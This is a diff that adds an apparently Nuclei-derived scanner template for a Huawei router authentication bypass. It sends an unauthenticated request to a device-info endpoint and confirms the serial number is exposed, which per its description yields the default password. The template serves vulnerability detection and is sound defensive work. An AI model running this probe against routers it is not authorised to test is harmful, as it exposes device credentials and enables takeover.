@@ -1,0 +1,43 @@
+id: huawei-router-auth-bypass
+name: Huawei Router - Authentication Bypass
+author: gy741
+severity: critical
+description: Huawei Routers are vulnerable to authentication bypass because the default password of this router is the last 8 characters of the device's serial number which exist on the back of the device.
+tags:
+- auth-bypass
+- router
+- edb
+- huawei
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/48310
+info:
+  cwe-id: CWE-288
+  cvss-score: 10
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+  imported-from: nuclei
+requests:
+- raw:
+  - 'GET /api/system/deviceinfo HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept: application/json, text/javascript, */*; q=0.01
+
+    Referer: {{BaseURL}}
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    condition: and
+    words:
+    - DeviceName
+    - SerialNumber
+    - HardwareVersion
